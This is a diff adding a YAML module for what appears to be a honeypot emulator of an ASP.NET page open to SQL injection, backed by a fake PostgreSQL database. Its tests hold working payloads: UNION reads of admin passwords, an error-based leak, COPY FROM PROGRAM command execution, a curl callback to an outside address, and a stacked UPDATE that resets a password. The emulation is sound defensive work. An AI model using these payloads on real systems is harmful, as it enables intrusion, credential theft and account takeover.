@@ -1,0 +1,66 @@
+# SQL injection to OS command.
+# The app concatenates ?ref= into its query. The core SQL engine (sandboxed) parses and answers it
+# from the session's fake database; COPY FROM PROGRAM goes to the shell emulator on the DB host.
+name: sqli-os-command
+category: attack-type
+delay:
+  base: {1: 0.1, 2: 0.3}
+  growth: {1: 0.08, 2: 0.15}
+stage_map:
+  sqli.view: 0
+  sqli.inject: 1
+  sqli.program: 2
+modules:
+  - name: track-ref
+    match: {path: /Track.aspx}
+    trigger: sqli
+    respond:
+      kind: sql
+      param: '{%c "track_param"%}'
+      # the developer's query: the same three columns, written their way
+      query: "{%pick "track_sql" "SELECT reference, amount, created_at FROM transfers WHERE reference = '{input}'" "SELECT t.reference, t.amount, t.created_at FROM transfers t WHERE t.reference = '{input}' ORDER BY t.created_at DESC" "select reference, amount, created_at from public.transfers where reference = '{input}'" "SELECT reference, amount, created_at FROM transfers WHERE reference = '{input}' LIMIT 1" "SELECT reference, amount, created_at\\r\\nFROM transfers\\r\\nWHERE reference = '{input}'"%}"
+      template: track.html
+      # how the developer let a database error out: ASP.NET's own error page (customErrors Off) or caught and printed
+{%- if eq (pick "sql_err_page" "ysod" "ysod" "inline") "ysod"%}
+      error_file: ysod.html{%end%}
+tests:
+  - name: a real reference is found and is not an attack
+    steps:
+      - request: {path: '/Track.aspx?{%c "track_param"%}={%template "trk_known"%}'}
+        expect: {status: 200, contains: ['{%template "trk_amt"%}'], stage: 0}
+  - name: the search box posts back in the page's form and is read the same way
+    steps:
+      - request: {path: /Track.aspx, form: {'{%c "track_param"%}': '{%template "trk_known"%}', __VIEWSTATEGENERATOR: '{%rnd "vsgen-track" "HEX" 8%}'}}
+        expect: {status: 200, contains: ['{%template "trk_amt"%}'], stage: 0}
+      - request: {path: /Track.aspx, form: {'{%c "track_param"%}': "'"}}
+        expect: {contains: ["42601: unterminated quoted string"], stage: 1}
+  - name: a stray quote shows the PostgreSQL error through Npgsql
+    steps:
+      - request: {path: "/Track.aspx?{%c "track_param"%}=%27"}
+        expect: {status: {%if eq (pick "sql_err_page" "ysod" "ysod" "inline") "ysod"%}500{%else%}200{%end%}, contains: ["Npgsql.PostgresException", "42601: unterminated quoted string"], stage: 1}
+  - name: UNION reads version and admin users
+    steps:
+      - request: {path: "/Track.aspx?{%c "track_param"%}=%27%20UNION%20SELECT%20version(),NULL,NULL--"}
+        expect: {contains: ["PostgreSQL 16.4"]}
+      - request: {path: "/Track.aspx?{%c "track_param"%}=%27%20UNION%20SELECT%20username||%27:%27||password,NULL,NULL%20FROM%20admin_users--"}
+        expect: {contains: ['{%template "au_svc"%}:']}
+  - name: error-based cast leaks a value
+    steps:
+      - request: {path: "/Track.aspx?{%c "track_param"%}=%27%20AND%201=CAST(current_user%20AS%20int)--"}
+        expect: {contains: ["22P02: invalid input syntax for type integer: &quot;postgres&quot;"]}
+  - name: COPY FROM PROGRAM runs on the fake DB host and reads back
+    steps:
+      - request: {path: "/Track.aspx?{%c "track_param"%}=%27;CREATE%20TABLE%20o(t%20text);COPY%20o%20FROM%20PROGRAM%20%27id%27--"}
+        expect: {status: 200, stage: 2}
+      - request: {path: "/Track.aspx?{%c "track_param"%}=%27%20UNION%20SELECT%20t,NULL,NULL%20FROM%20o--"}
+        expect: {contains: ["uid=112(postgres)"]}
+  - name: callbacks fail like an egress firewall
+    steps:
+      - request: {path: "/Track.aspx?{%c "track_param"%}=%27;COPY%20(SELECT%201)%20TO%20PROGRAM%20%27curl%20http://203.0.113.9/x%27--"}
+        expect: {contains: ["38000: program"]}
+  - name: password changed by stacked UPDATE logs in
+    requires: [login-bruteforce]
+    steps:
+      - request: {path: "/Track.aspx?{%c "track_param"%}=%27;UPDATE%20admin_users%20SET%20password=%27Owned2026%27%20WHERE%20username=%27{%template "au_support"%}%27--"}
+      - request: {path: "${admin_login}", form: {'{%template "login_user_name"%}': '{%template "au_support"%}', '{%template "login_pass_name"%}': Owned2026}}
+        expect: {status: 302}
